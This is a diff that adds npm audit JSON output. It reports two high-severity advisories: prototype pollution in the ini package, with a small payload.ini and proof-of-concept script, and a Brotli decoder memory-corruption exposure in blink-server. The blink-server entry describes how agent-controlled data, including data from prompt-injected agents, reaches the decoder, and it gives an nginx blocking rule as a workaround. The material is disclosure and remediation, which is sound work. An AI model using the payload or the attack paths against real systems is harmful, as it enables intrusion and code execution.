@@ -1,0 +1,118 @@
+{
+  "actions": [
+    {
+      "action": "review",
+      "module": "ini",
+      "resolves": [
+        {
+          "id": 1093224,
+          "path": ".>ini",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ]
+    },
+    {
+      "action": "review",
+      "module": "blink-server",
+      "resolves": [
+        {
+          "id": 1255108,
+          "path": ".>blink-server",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ]
+    }
+  ],
+  "advisories": {
+    "1093224": {
+      "findings": [
+        {
+          "version": "1.3.5",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/npm/ini/commit/56d2805e07ccd94e2ba0984ac9240ff02d44b6f1\n- https://www.npmjs.com/advisories/1589\n- https://snyk.io/vuln/SNYK-JS-INI-1048974\n- https://nvd.nist.gov/vuln/detail/CVE-2020-7788\n- https://lists.debian.org/debian-lts-announce/2020/12/msg00032.html\n- https://github.com/advisories/GHSA-qqgx-2p2h-9c37",
+      "created": "2020-12-10T16:53:45.000Z",
+      "id": 1093224,
+      "npm_advisory_id": null,
+      "overview": "### Overview\nThe `ini` npm package before version 1.3.6 has a Prototype Pollution vulnerability.\n\nIf an attacker submits a malicious INI file to an application that parses it with `ini.parse`, they will pollute the prototype on the application. This can be exploited further depending on the context.\n\n### Patches\n\nThis has been patched in 1.3.6.\n\n### Steps to reproduce\n\npayload.ini\n```\n[__proto__]\npolluted = \"polluted\"\n```\n\npoc.js:\n```\nvar fs = require('fs')\nvar ini = require('ini')\n\nvar parsed = ini.parse(fs.readFileSync('./payload.ini', 'utf-8'))\nconsole.log(parsed)\nconsole.log(parsed.__proto__)\nconsole.log(polluted)\n```\n\n```\n> node poc.js\n{}\n{ polluted: 'polluted' }\n{ polluted: 'polluted' }\npolluted\n```",
+      "reported_by": null,
+      "title": "ini before 1.3.6 vulnerable to Prototype Pollution via ini.parse",
+      "metadata": null,
+      "cves": [
+        "CVE-2020-7788"
+      ],
+      "access": "public",
+      "severity": "high",
+      "module_name": "ini",
+      "vulnerable_versions": "<1.3.6",
+      "github_advisory_id": "GHSA-qqgx-2p2h-9c37",
+      "recommendation": "Upgrade to version 1.3.6 or later",
+      "patched_versions": ">=1.3.6",
+      "updated": "2023-08-31T23:39:55.000Z",
+      "cvss": {
+        "score": 7.3,
+        "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L"
+      },
+      "cwe": [
+        "CWE-1321"
+      ],
+      "url": "https://github.com/advisories/GHSA-qqgx-2p2h-9c37"
+    },
+    "1255108": {
+      "findings": [
+        {
+          "version": "0.1.5",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/coder/blink/security/advisories/GHSA-fqv4-87wh-p5jg\n- https://github.com/coder/blink/pull/314\n- https://github.com/coder/blink/commit/37ff31936d5430b15c0eefd03ac66092181ffa92\n- https://github.com/coder/blink/releases/tag/blink-server-0.1.6\n- https://nodejs.org/en/blog/vulnerability/october-2026-security-releases\n- https://github.com/advisories/GHSA-fqv4-87wh-p5jg",
+      "created": "2026-12-29T23:26:50.000Z",
+      "id": 1255108,
+      "npm_advisory_id": null,
+      "overview": "### Summary\n\nThis advisory covers blink-server's exposure to CVE-2026-111497, an out-of-bounds write in the Brotli decoder bundled with Node.js. The vulnerable code is part of Node.js, not blink-server. blink-server is affected for two reasons: its Docker images bundle a vulnerable Node.js version, and it passes data controlled by agents to that decoder.\n\nAgent-controlled data reaches the decoder on two paths:\n\n- The OTLP ingestion routes `POST /api/otlp/v1/traces` and `POST /api/otlp/v1/logs` decompress protobuf request bodies (`Content-Type: application/x-protobuf`) according to the `Content-Encoding` header. When the header contains `br`, `internal/api/src/routes/otlp/convert.ts` passes the body to `brotliDecompressSync` from `node:zlib`. `/v1/traces` accepts an agent invocation token or deployment token, and `/v1/logs` accepts a deployment token. blink-server injects a non-expiring deployment token into every agent container it starts (`BLINK_DEPLOYMENT_TOKEN`), so any code running inside an agent can reach both routes.\n- blink-server uses Node.js `fetch` to deliver chat messages and proxied webhook requests to agent containers. `fetch` transparently decompresses any response that carries `Content-Encoding: br` through the same decoder, so an agent can return a crafted Brotli stream without presenting a token.\n\nA crafted Brotli stream can corrupt decoder memory and may lead to code execution in the blink-server process.\n\nThe `ghcr.io/coder/blink-server` Docker images bundle their own Node.js runtime. In 0.1.5 and earlier, that runtime is affected (0.1.5 ships Node.js 22.23.2).\n\n> **Note:** Exploitation requires the ability to run code inside a Blink agent, for example by deploying a malicious agent, compromising an existing one, or using prompt injection to make an agent run attacker-chosen code. Researchers have demonstrated code execution against an official Node.js build, though not reliably on every attempt. It has not been reproduced against blink-server. A failed attempt is likely to crash the blink-server process.\n\n### Impact\n\nAn attacker who can run code inside a Blink agent, or who otherwise obtains an agent token, may be able to run code as the user that runs blink-server. That gives access to blink-server's configuration, database credentials, and the secrets of every agent it manages. The default Docker deployment mounts the host Docker socket into the blink-server container so it can start agent containers, so code execution in blink-server can lead to control of the Docker host. Where code execution does not succeed, the attacker can still crash the process.\n\n### Patches\n\nFixed in blink-server 0.1.6. The Docker images `ghcr.io/coder/blink-server:blink-server-0.1.6` and `ghcr.io/coder/blink-server:latest` bundle Node.js 22.23.4, which includes the upstream Brotli fix. blink-server's own code is unchanged; the fix is the runtime upgrade.\n\nInstallations from npm run on the system Node.js rather than a bundled runtime. Because `0.1.6` contains no code change, upgrading the blink-server npm package does not fix these installations. They remain affected until Node.js is upgraded to 22.23.4, 24.22.1 or 26.12.1 or later (depending on the release line).\n\nInstallations that run blink-server on Bun are affected on Bun 1.4.3 and earlier, which bundle the same vulnerable decoder. Upgrade Bun to 1.4.4 or later.\n\n### Workarounds\n\nConfigure a reverse proxy or WAF in front of blink-server to reject requests to `/api/otlp/` whose `Content-Encoding` header contains `br`, compared case-insensitively. For example, in nginx:\n\n```nginx\nlocation /api/otlp/ {\n    if ($http_content_encoding ~* \"br\") { return 415; }\n    proxy_pass http://blink-server;\n}\n```\n\nThis does not affect normal telemetry: the bundled OpenTelemetry collector and the Blink agent SDK never send Brotli-compressed bodies. It is only a partial mitigation. Agents prefer reaching blink-server directly over the Docker host network rather than through the access URL, which bypasses the proxy, and responses from agents to blink-server do not pass through it at all. Upgrading is the only complete fix.\n\n### Resources\n\n- https://nodejs.org/en/blog/vulnerability/october-2026-security-releases\n- https://github.com/coder/blink/pull/314\n- https://github.com/coder/blink/commit/37ff31936d5430b15c0eefd03ac66092181ffa92\n- https://github.com/coder/blink/releases/tag/blink-server-0.1.6",
+      "reported_by": null,
+      "title": "blink-server: Agent-authenticated OTLP requests reach the Node.js Brotli decoder (CVE-2026-111497)",
+      "metadata": null,
+      "cves": [],
+      "access": "public",
+      "severity": "high",
+      "module_name": "blink-server",
+      "vulnerable_versions": "<=0.1.5",
+      "github_advisory_id": "GHSA-fqv4-87wh-p5jg",
+      "recommendation": "Upgrade to version 0.1.6 or later",
+      "patched_versions": ">=0.1.6",
+      "updated": "2026-12-29T23:26:53.000Z",
+      "cvss": {
+        "score": 7.5,
+        "vectorString": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:H/A:H"
+      },
+      "cwe": [
+        "CWE-787"
+      ],
+      "url": "https://github.com/advisories/GHSA-fqv4-87wh-p5jg"
+    }
+  },
+  "muted": [],
+  "metadata": {
+    "vulnerabilities": {
+      "info": 0,
+      "low": 0,
+      "moderate": 0,
+      "high": 2,
+      "critical": 0
+    },
+    "dependencies": 3,
+    "devDependencies": 0,
+    "optionalDependencies": 0,
+    "totalDependencies": 3
+  }
+}
